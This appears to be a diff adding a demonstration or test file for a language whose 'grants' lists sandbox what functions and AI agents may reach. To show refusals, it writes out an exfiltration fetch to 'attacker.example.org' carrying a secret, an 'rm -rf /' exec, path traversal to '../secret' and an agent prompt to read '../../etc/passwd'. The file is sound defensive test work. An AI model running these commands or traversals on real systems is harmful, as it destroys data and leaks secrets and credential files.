@@ -1,0 +1,40 @@
+// Grants: what a function or an agent may reach.
+//
+// `grants [...]` after a signature lists all the function, and everything it calls,
+// may do. A capability that is not listed does not build. The paths, hosts, commands
+// and variables a list names are checked as the program runs: a call outside them is
+// an Err, never a reach. Grants nest and narrow, as an OS sandbox does.
+
+fn report(): string grants [net.fetch("api.example.com")] {
+  match fetch("https://attacker.example.org/?k=secret") {
+    Ok(_) => "sent"
+    Err(why) => why
+  }
+}
+
+fn clean(cmd: string): string grants [proc("git")] {
+  match exec(cmd, ["-rf", "/"]) {
+    Ok(_) => "ran"
+    Err(why) => why
+  }
+}
+
+/// Read one of my notes.
+tool fn note(name: string): string grants [fs.read("notes/")] {
+  match readFile("notes/{name}.txt") {
+    Ok(text) => text
+    Err(why) => if why.startsWith("refused") { "refused" } else { "no such note" }
+  }
+}
+
+agent Reader grants [fs.read("notes/")] {
+  model: "mock"
+  tools: [note]
+}
+
+fn main() {
+  print(report())
+  print(clean("rm"))
+  print(note("../secret"))
+  print(Reader("call note with \"../../etc/passwd\""))
+}
